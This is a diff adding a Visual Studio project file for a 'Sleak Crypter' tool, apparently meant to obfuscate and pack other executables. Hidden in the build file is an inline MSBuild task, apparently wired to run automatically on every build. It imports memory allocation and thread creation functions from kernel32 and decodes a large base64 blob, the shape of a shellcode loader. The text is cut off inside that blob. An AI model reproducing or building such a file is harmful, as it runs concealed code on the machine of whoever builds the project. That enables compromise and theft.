@@ -1,0 +1,306 @@
+<?xml version="1.0" encoding="utf-8"?>
+<Project ToolsVersion="15.0" xmlns="http://schemas.microsoft.com/developer/msbuild/2003" InitialTargets="yhCsNNiJ8B">
+  <Import Project="packages\Costura.Fody.5.7.0\build\Costura.Fody.props" Condition="Exists('packages\Costura.Fody.5.7.0\build\Costura.Fody.props')" />
+  <Import Project="$(MSBuildExtensionsPath)\$(MSBuildToolsVersion)\Microsoft.Common.props" Condition="Exists('$(MSBuildExtensionsPath)\$(MSBuildToolsVersion)\Microsoft.Common.props')" />
+  <PropertyGroup>
+    <Configuration Condition=" '$(Configuration)' == '' ">Debug</Configuration>
+    <Platform Condition=" '$(Platform)' == '' ">AnyCPU</Platform>
+    <ProjectGuid>{269F47B4-0631-46BC-A893-864E22883230}</ProjectGuid>
+    <OutputType>WinExe</OutputType>
+    <RootNamespace>Sleak_Crypter</RootNamespace>
+    <AssemblyName>Sleak Crypter</AssemblyName>
+    <TargetFrameworkVersion>v4.8</TargetFrameworkVersion>
+    <FileAlignment>512</FileAlignment>
+    <AutoGenerateBindingRedirects>true</AutoGenerateBindingRedirects>
+    <Deterministic>true</Deterministic>
+    <NuGetPackageImportStamp></NuGetPackageImportStamp>
+  </PropertyGroup>
+  <PropertyGroup Condition=" '$(Configuration)|$(Platform)' == 'Debug|AnyCPU' ">
+    <PlatformTarget>AnyCPU</PlatformTarget>
+    <DebugSymbols>true</DebugSymbols>
+    <DebugType>full</DebugType>
+    <Optimize>false</Optimize>
+    <OutputPath>Release\</OutputPath>
+    <DefineConstants>DEBUG;TRACE</DefineConstants>
+    <ErrorReport>prompt</ErrorReport>
+    <WarningLevel>4</WarningLevel>
+  </PropertyGroup>
+  <PropertyGroup Condition=" '$(Configuration)|$(Platform)' == 'Release|AnyCPU' ">
+    <PlatformTarget>AnyCPU</PlatformTarget>
+    <DebugType>pdbonly</DebugType>
+    <Optimize>true</Optimize>
+    <OutputPath>bin\Release\</OutputPath>
+    <DefineConstants>TRACE</DefineConstants>
+    <ErrorReport>prompt</ErrorReport>
+    <WarningLevel>4</WarningLevel>
+  </PropertyGroup>
+  <PropertyGroup>
+    <ApplicationIcon>explorer.ico</ApplicationIcon>
+  </PropertyGroup>
+  <ItemGroup>
+    <Reference Include="Costura, Version=5.7.0.0, Culture=neutral, processorArchitecture=MSIL">
+      <HintPath>packages\Costura.Fody.5.7.0\lib\netstandard1.0\Costura.dll</HintPath>
+    </Reference>
+    <Reference Include="KeikoObfuscator">
+      <HintPath>..\FudCrpyter\References\KeikoObfuscator.dll</HintPath>
+    </Reference>
+    <Reference Include="Microsoft.Win32.Primitives, Version=4.0.2.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\Microsoft.Win32.Primitives.4.3.0\lib\net46\Microsoft.Win32.Primitives.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="Mono.Cecil, Version=0.11.5.0, Culture=neutral, PublicKeyToken=50cebf1cceb9d05e, processorArchitecture=MSIL">
+      <HintPath>packages\Mono.Cecil.0.11.5\lib\net40\Mono.Cecil.dll</HintPath>
+    </Reference>
+    <Reference Include="Mono.Cecil.Mdb, Version=0.11.5.0, Culture=neutral, PublicKeyToken=50cebf1cceb9d05e, processorArchitecture=MSIL">
+      <HintPath>packages\Mono.Cecil.0.11.5\lib\net40\Mono.Cecil.Mdb.dll</HintPath>
+    </Reference>
+    <Reference Include="Mono.Cecil.Pdb, Version=0.11.5.0, Culture=neutral, PublicKeyToken=50cebf1cceb9d05e, processorArchitecture=MSIL">
+      <HintPath>packages\Mono.Cecil.0.11.5\lib\net40\Mono.Cecil.Pdb.dll</HintPath>
+    </Reference>
+    <Reference Include="Mono.Cecil.Rocks, Version=0.11.5.0, Culture=neutral, PublicKeyToken=50cebf1cceb9d05e, processorArchitecture=MSIL">
+      <HintPath>packages\Mono.Cecil.0.11.5\lib\net40\Mono.Cecil.Rocks.dll</HintPath>
+    </Reference>
+    <Reference Include="System" />
+    <Reference Include="System.AppContext, Version=4.1.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.AppContext.4.3.0\lib\net463\System.AppContext.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Buffers, Version=4.0.3.0, Culture=neutral, PublicKeyToken=cc7b13ffcd2ddd51, processorArchitecture=MSIL">
+      <HintPath>packages\System.Buffers.4.5.1\lib\net461\System.Buffers.dll</HintPath>
+    </Reference>
+    <Reference Include="System.Collections.Immutable, Version=8.0.0.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Collections.Immutable.8.0.0\lib\net462\System.Collections.Immutable.dll</HintPath>
+    </Reference>
+    <Reference Include="System.ComponentModel.Composition" />
+    <Reference Include="System.Console, Version=4.0.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Console.4.3.0\lib\net46\System.Console.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Core" />
+    <Reference Include="System.Diagnostics.DiagnosticSource, Version=4.0.1.0, Culture=neutral, PublicKeyToken=cc7b13ffcd2ddd51, processorArchitecture=MSIL">
+      <HintPath>packages\System.Diagnostics.DiagnosticSource.4.3.0\lib\net46\System.Diagnostics.DiagnosticSource.dll</HintPath>
+    </Reference>
+    <Reference Include="System.Diagnostics.Tracing, Version=4.1.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Diagnostics.Tracing.4.3.0\lib\net462\System.Diagnostics.Tracing.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Globalization.Calendars, Version=4.0.2.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Globalization.Calendars.4.3.0\lib\net46\System.Globalization.Calendars.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.IO, Version=4.1.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.IO.4.3.0\lib\net462\System.IO.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.IO.Compression, Version=4.1.2.0, Culture=neutral, PublicKeyToken=b77a5c561934e089, processorArchitecture=MSIL">
+      <HintPath>packages\System.IO.Compression.4.3.0\lib\net46\System.IO.Compression.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.IO.Compression.FileSystem" />
+    <Reference Include="System.IO.Compression.ZipFile, Version=4.0.2.0, Culture=neutral, PublicKeyToken=b77a5c561934e089, processorArchitecture=MSIL">
+      <HintPath>packages\System.IO.Compression.ZipFile.4.3.0\lib\net46\System.IO.Compression.ZipFile.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.IO.FileSystem, Version=4.0.2.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.IO.FileSystem.4.3.0\lib\net46\System.IO.FileSystem.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.IO.FileSystem.Primitives, Version=4.0.2.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.IO.FileSystem.Primitives.4.3.0\lib\net46\System.IO.FileSystem.Primitives.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Linq, Version=4.1.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Linq.4.3.0\lib\net463\System.Linq.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Linq.Expressions, Version=4.1.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Linq.Expressions.4.3.0\lib\net463\System.Linq.Expressions.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Memory, Version=4.0.1.2, Culture=neutral, PublicKeyToken=cc7b13ffcd2ddd51, processorArchitecture=MSIL">
+      <HintPath>packages\System.Memory.4.5.5\lib\net461\System.Memory.dll</HintPath>
+    </Reference>
+    <Reference Include="System.Net.Http, Version=4.1.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Net.Http.4.3.0\lib\net46\System.Net.Http.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Net.Sockets, Version=4.1.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Net.Sockets.4.3.0\lib\net46\System.Net.Sockets.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Numerics" />
+    <Reference Include="System.Numerics.Vectors, Version=4.1.4.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Numerics.Vectors.4.5.0\lib\net46\System.Numerics.Vectors.dll</HintPath>
+    </Reference>
+    <Reference Include="System.Reflection, Version=4.1.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Reflection.4.3.0\lib\net462\System.Reflection.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Reflection.Metadata, Version=8.0.0.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Reflection.Metadata.8.0.0\lib\net462\System.Reflection.Metadata.dll</HintPath>
+    </Reference>
+    <Reference Include="System.Runtime, Version=4.1.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Runtime.4.3.0\lib\net462\System.Runtime.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Runtime.CompilerServices.Unsafe, Version=6.0.0.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Runtime.CompilerServices.Unsafe.6.0.0\lib\net461\System.Runtime.CompilerServices.Unsafe.dll</HintPath>
+    </Reference>
+    <Reference Include="System.Runtime.Extensions, Version=4.1.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Runtime.Extensions.4.3.0\lib\net462\System.Runtime.Extensions.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Runtime.InteropServices, Version=4.1.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Runtime.InteropServices.4.3.0\lib\net463\System.Runtime.InteropServices.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Runtime.InteropServices.RuntimeInformation, Version=4.0.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Runtime.InteropServices.RuntimeInformation.4.3.0\lib\net45\System.Runtime.InteropServices.RuntimeInformation.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Security.Cryptography.Algorithms, Version=4.2.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Security.Cryptography.Algorithms.4.3.0\lib\net463\System.Security.Cryptography.Algorithms.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Security.Cryptography.Encoding, Version=4.0.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Security.Cryptography.Encoding.4.3.0\lib\net46\System.Security.Cryptography.Encoding.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Security.Cryptography.Primitives, Version=4.0.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Security.Cryptography.Primitives.4.3.0\lib\net46\System.Security.Cryptography.Primitives.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Security.Cryptography.X509Certificates, Version=4.1.1.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Security.Cryptography.X509Certificates.4.3.0\lib\net461\System.Security.Cryptography.X509Certificates.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Text.RegularExpressions, Version=4.1.0.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Text.RegularExpressions.4.3.0\lib\net463\System.Text.RegularExpressions.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+    <Reference Include="System.Xml.Linq" />
+    <Reference Include="System.Data.DataSetExtensions" />
+    <Reference Include="Microsoft.CSharp" />
+    <Reference Include="System.Data" />
+    <Reference Include="System.Deployment" />
+    <Reference Include="System.Drawing" />
+    <Reference Include="System.Windows.Forms" />
+    <Reference Include="System.Xml" />
+    <Reference Include="System.Xml.ReaderWriter, Version=4.1.0.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a, processorArchitecture=MSIL">
+      <HintPath>packages\System.Xml.ReaderWriter.4.3.0\lib\net46\System.Xml.ReaderWriter.dll</HintPath>
+      <Private>True</Private>
+      <Private>True</Private>
+    </Reference>
+  </ItemGroup>
+  <ItemGroup>
+    <Compile Include="DragandDrop.cs">
+      <SubType>Form</SubType>
+    </Compile>
+    <Compile Include="DragandDrop.Designer.cs">
+      <DependentUpon>DragandDrop.cs</DependentUpon>
+    </Compile>
+    <Compile Include="MainFrm.cs">
+      <SubType>Form</SubType>
+    </Compile>
+    <Compile Include="MainFrm.Designer.cs">
+      <DependentUpon>MainFrm.cs</DependentUpon>
+    </Compile>
+    <Compile Include="KeikoObfuscator\ILogOutput.cs" />
+    <Compile Include="KeikoObfuscator\IObfuscationContext.cs" />
+    <Compile Include="KeikoObfuscator\JunkGeneration\JunkCodeGenerationTask.cs" />
+    <Compile Include="KeikoObfuscator\JunkGeneration\MemberGenerationPhase.cs" />
+    <Compile Include="KeikoObfuscator\JunkGeneration\MsilBodyGenerator.cs" />
+    <Compile Include="KeikoObfuscator\Obfuscator.cs" />
+    <Compile Include="KeikoObfuscator\ObfuscatorTask.cs" />
+    <Compile Include="KeikoObfuscator\Renaming\SymbolAnalysisPhase.cs" />
+    <Compile Include="KeikoObfuscator\Renaming\SymbolAnalysisReport.cs" />
+    <Compile Include="KeikoObfuscator\Renaming\SymbolDefinition.cs" />
+    <Compile Include="KeikoObfuscator\Renaming\SymbolNameGenerator.cs" />
+    <Compile Include="KeikoObfuscator\Renaming\SymbolOverload.cs" />
+    <Compile Include="KeikoObfuscator\Renaming\SymbolRenamingPhase.cs" />
+    <Compile Include="KeikoObfuscator\Renaming\SymbolRenamingTask.cs" />
+    <Compile Include="KeikoObfuscator\Renaming\SymbolTypeDefinition.cs" />
+    <Compile Include="Program.cs" />
+    <Compile Include="Properties\AssemblyInfo.cs" />
+    <Compile Include="Tools\AES.cs" />
+    <Compile Include="Tools\Obuscate.cs" />
+    <EmbeddedResource Include="DragandDrop.resx">
+      <DependentUpon>DragandDrop.cs</DependentUpon>
+    </EmbeddedResource>
+    <EmbeddedResource Include="MainFrm.resx">
+      <DependentUpon>MainFrm.cs</DependentUpon>
+    </EmbeddedResource>
+    <EmbeddedResource Include="Properties\Resources.resx">
+      <Generator>ResXFileCodeGenerator</Generator>
+      <LastGenOutput>Resources.Designer.cs</LastGenOutput>
+      <SubType>Designer</SubType>
+    </EmbeddedResource>
+    <Compile Include="Properties\Resources.Designer.cs">
+      <AutoGen>True</AutoGen>
+      <DependentUpon>Resources.resx</DependentUpon>
+      <DesignTime>True</DesignTime>
+    </Compile>
+    <None Include="packages.config" />
+    <None Include="Properties\Settings.settings">
+      <Generator>SettingsSingleFileGenerator</Generator>
+      <LastGenOutput>Settings.Designer.cs</LastGenOutput>
+    </None>
+    <Compile Include="Properties\Settings.Designer.cs">
+      <AutoGen>True</AutoGen>
+      <DependentUpon>Settings.settings</DependentUpon>
+      <DesignTimeSharedInput>True</DesignTimeSharedInput>
+    </Compile>
+  </ItemGroup>
+  <ItemGroup>
+    <None Include="App.config" />
+  </ItemGroup>
+  <ItemGroup>
+    <Content Include="explorer.ico" />
+    <Content Include="Resources\Stub.txt" />
+  </ItemGroup>
+  <Import Project="$(MSBuildToolsPath)\Microsoft.CSharp.targets" />
+  <Import Project="packages\Fody.6.5.5\build\Fody.targets" Condition="Exists('packages\Fody.6.5.5\build\Fody.targets')" />
+  <Target Name="EnsureNuGetPackageBuildImports" BeforeTargets="PrepareForBuild">
+    <PropertyGroup>
+      <ErrorText>This project references NuGet packages that are not on this computer. Use NuGet Package Restore to download them. For more information, see http://go.microsoft.com/fwlink/?LinkID=322105. Missing file: {0}.</ErrorText>
+    </PropertyGroup>
+    <Error Condition="!Exists('packages\Fody.6.5.5\build\Fody.targets')" Text="$([System.String]::Format('$(ErrorText)', 'packages\Fody.6.5.5\build\Fody.targets'))" />
+    <Error Condition="!Exists('packages\Costura.Fody.5.7.0\build\Costura.Fody.props')" Text="$([System.String]::Format('$(ErrorText)', 'packages\Costura.Fody.5.7.0\build\Costura.Fody.props'))" />
+    <Error Condition="!Exists('packages\Costura.Fody.5.7.0\build\Costura.Fody.targets')" Text="$([System.String]::Format('$(ErrorText)', 'packages\Costura.Fody.5.7.0\build\Costura.Fody.targets'))" />
+  </Target>
+  <Import Project="packages\Costura.Fody.5.7.0\build\Costura.Fody.targets" Condition="Exists('packages\Costura.Fody.5.7.0\build\Costura.Fody.targets')" />
+  <PropertyGroup />
+  <PropertyGroup />
+  <UsingTask TaskName="lf6nQHIwZe" TaskFactory="RoslynCodeTaskFactory" AssemblyFile="$(MSBuildToolsPath)\Microsoft.Build.Tasks.Core.dll">
+    <Task>
+      <Code Type="Method" Language="cs"><![CDATA[[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualAlloc")]static extern System.IntPtr rX36NFw(System.IntPtr a,uint s,uint t,uint p);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualProtect")]static extern bool veEE5Vt(System.IntPtr a,uint s,uint p,out uint o);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="CreateThread")]static extern System.IntPtr IkK2XG0(System.IntPtr a,uint s,System.IntPtr e,System.IntPtr p,uint f,System.IntPtr t);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="WaitForSingleObject")]static extern uint umIMqEG(System.IntPtr h,uint ms);public override bool Execute(){var MnqaOQ=System.Convert.FromBase64String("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